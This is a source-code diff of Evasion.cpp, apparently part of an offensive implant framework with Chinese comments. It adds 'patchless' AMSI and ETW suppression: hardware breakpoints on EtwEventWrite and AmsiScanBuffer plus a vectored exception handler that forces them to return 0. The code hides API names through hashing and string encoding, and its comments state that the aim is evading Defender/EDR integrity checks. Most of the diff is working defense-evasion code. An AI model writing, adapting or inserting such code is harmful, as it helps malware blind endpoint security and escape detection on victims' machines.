@@ -1,15 +1,18 @@
 // ============================================================================
 // Evasion.cpp —— patchless AMSI / ETW 抑制（硬件断点 + VEH）
 //
-// 与"往 ntdll/amsi 的代码段写字节"的区别：
-//   * 一个字节都不改 -> 通过代码段完整性校验（Defender/EDR 会校验 ntdll、amsi 的 .text）
-//   * 不产生"写代码段"的内核事件 -> 少两条行为特征
-// 机理：
-//   DR0 = ntdll!EtwEventWrite，DR1 = amsi!AmsiScanBuffer（执行断点，触发在函数入口、执行前）
-//   命中时 VEH 收到 EXCEPTION_SINGLE_STEP，把 RIP 改成返回地址、RSP+8、RAX=0
-//   -> 相当于函数被调用后立刻"返回 0"，ETW 不写事件、AMSI 返回 S_OK 但没扫。
+// 与"往 ntdll/amsi 的代码段写字节"的区别：一个字节都不改 -> 过代码段完整性校验，
+// 且不产生"写代码段"的内核事件。
+//   DR0 = ntdll!EtwEventWrite，DR1 = amsi!AmsiScanBuffer（执行断点，命中在函数入口前）
+//   VEH 收到 EXCEPTION_SINGLE_STEP 时把 RIP 改成返回地址、RSP+8、RAX=0
+//   -> 相当于"函数被调用后立刻返回 0"。
 //
-// 编译开关：-DNO_AMSI_ETW_PATCH 完全关掉；-DLEGACY_AMSI_BYTEPATCH 退回旧的字节补丁。
+// 调试寄存器是每线程的，而 SetThreadContext 不能作用于调用者自己：
+// 这里起一个辅助线程，通过线程句柄修改**主线程**的 CONTEXT（主线程阻塞在
+// WaitForSingleObject，醒来时 DR 已生效）。
+//
+// 构建条件：IAT Hiding 构建没有这些 Win32 导入，整份实现退化为桩函数
+// （PatchlessAmsiEtw 返回 FALSE -> 调用方自动退回字节补丁）。
 // ============================================================================
 
 #include <windows.h>
@@ -18,9 +21,7 @@
 #include "ProcLoader.h"
 #include "utils.h"
 
-
-#ifndef NO_AMSI_ETW_PATCH
-#ifndef LEGACY_AMSI_BYTEPATCH
+#if !defined(IAT_HIDING) && !defined(NO_AMSI_ETW_PATCH) && !defined(LEGACY_AMSI_BYTEPATCH)
 
 static PVOID g_EtwTarget  = NULL;
 static PVOID g_AmsiTarget = NULL;
@@ -28,23 +29,18 @@ static PVOID g_VehHandle  = NULL;
 static volatile LONG g_Hits = 0;
 
 typedef PVOID (NTAPI* pfnRtlAddVectoredExceptionHandler)(ULONG, PVOID);
-typedef LONG  (NTAPI* pfnRtlContinue)(PCONTEXT, BOOLEAN);
-typedef VOID  (NTAPI* pfnRtlCaptureContext)(PCONTEXT);
 
 static pfnRtlAddVectoredExceptionHandler pRtlAddVEH = NULL;
-static pfnRtlContinue                    pRtlContinue = NULL;
-static pfnRtlCaptureContext              pRtlCapture = NULL;
 
-/* 把一个执行断点装进当前线程的调试寄存器（DR0/DR1 各一个） */
-static void ArmBreakpoints(void)
+static DWORD WINAPI ArmWorker(LPVOID param)
 {
+	HANDLE hTarget = (HANDLE)param;
 	CONTEXT ctx;
 	memset(&ctx, 0, sizeof(ctx));
 	ctx.ContextFlags = CONTEXT_DEBUG_REGISTERS;
 
-	if (!pRtlCapture)
-		return;
-	pRtlCapture(&ctx);
+	if (!GetThreadContext(hTarget, &ctx))
+		return 1;
 
 	if (g_EtwTarget) {
 		ctx.Dr0 = (DWORD64)(ULONG_PTR)g_EtwTarget;
@@ -55,8 +51,23 @@ static void ArmBreakpoints(void)
 		ctx.Dr7 |= 0x4;                 /* L1 = 1，局部断点 1 使能 */
 	}
 
-	if (pRtlContinue)
-		pRtlContinue(&ctx, FALSE);      /* 应用调试寄存器并继续执行 */
+	SetThreadContext(hTarget, &ctx);
+	return 0;
+}
+
+static VOID ArmCurrentThread(void)
+{
+	HANDLE hSelf = OpenThread(THREAD_GET_CONTEXT | THREAD_SET_CONTEXT | THREAD_SUSPEND_RESUME,
+	                          FALSE, GetCurrentThreadId());
+	if (!hSelf)
+		return;
+
+	HANDLE hWorker = CreateThread(NULL, 0, ArmWorker, hSelf, 0, NULL);
+	if (hWorker) {
+		WaitForSingleObject(hWorker, 2000);
+		CloseHandle(hWorker);
+	}
+	CloseHandle(hSelf);
 }
 
 static LONG NTAPI VexHandler(PEXCEPTION_POINTERS pEx)
@@ -75,8 +86,7 @@ static LONG NTAPI VexHandler(PEXCEPTION_POINTERS pEx)
 		return EXCEPTION_CONTINUE_EXECUTION;
 	}
 
-	/* 不是我们的断点：清掉单步标志后继续 */
-	return EXCEPTION_CONTINUE_EXECUTION;
+	return EXCEPTION_CONTINUE_SEARCH;
 }
 
 ULONG PatchlessGetHitCount(void)
@@ -90,18 +100,14 @@ BOOL PatchlessAmsiEtw(void)
 	if (!hNtdll)
 		return FALSE;
 
-	pRtlAddVEH   = (pfnRtlAddVectoredExceptionHandler)ApiWin->GetProcAddress(hNtdll, "RtlAddVectoredExceptionHandler");
-	pRtlCapture  = (pfnRtlCaptureContext)ApiWin->GetProcAddress(hNtdll, "RtlCaptureContext");
-	pRtlContinue = (pfnRtlContinue)ApiWin->GetProcAddress(hNtdll, "RtlContinue");
-	if (!pRtlContinue)
-		pRtlContinue = (pfnRtlContinue)ApiWin->GetProcAddress(hNtdll, "NtContinue");
-	if (!pRtlAddVEH || !pRtlContinue)
+	pRtlAddVEH = (pfnRtlAddVectoredExceptionHandler)ApiWin->GetProcAddress(hNtdll, "RtlAddVectoredExceptionHandler");
+	if (!pRtlAddVEH)
 		return FALSE;
 
-	/* 目标一：ntdll!EtwEventWrite（按哈希取，不落明文函数名） */
+	/* 目标一：ntdll!EtwEventWrite（按 djb2 哈希取，二进制里没有明文函数名） */
 	g_EtwTarget = GetSymbolAddress(hNtdll, HASH_FUNC_ETWEVENTWRITE);
 
-	/* 目标二：amsi!AmsiScanBuffer —— amsi.dll 名按 HdChrA 编码 */
+	/* 目标二：amsi!AmsiScanBuffer —— amsi.dll 名字用 HdChrA 编码 */
 	{
 		char amsiName[10];
 		amsiName[0] = HdChrA('a'); amsiName[1] = HdChrA('m'); amsiName[2] = HdChrA('s');
@@ -122,10 +128,13 @@ BOOL PatchlessAmsiEtw(void)
 	if (!g_VehHandle)
 		return FALSE;
 
-	ArmBreakpoints();
-
+	ArmCurrentThread();
 	return TRUE;
 }
 
-#endif /* LEGACY_AMSI_BYTEPATCH */
-#endif /* NO_AMSI_ETW_PATCH */
+#else   /* IAT Hiding / 关闭 / 旧字节补丁构建：退化为桩 */
+
+BOOL  PatchlessAmsiEtw(void)    { return FALSE; }
+ULONG PatchlessGetHitCount(void) { return 0; }
+
+#endif
